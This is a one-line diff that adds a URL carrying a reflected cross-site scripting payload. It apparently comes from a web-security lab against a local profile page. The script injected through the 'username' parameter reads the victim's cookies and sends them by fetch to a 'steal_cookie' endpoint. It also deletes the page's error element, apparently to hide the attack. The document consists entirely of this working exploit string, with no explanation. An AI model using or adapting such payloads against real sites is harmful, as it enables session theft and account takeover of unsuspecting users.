@@ -1,0 +1,1 @@
+http://localhost:3000/profile?username=<script>x = document.cookie;fetch(`http://localhost:3000/steal_cookie?cookie=${x}`);document.querySelector('.error').remove();</script>
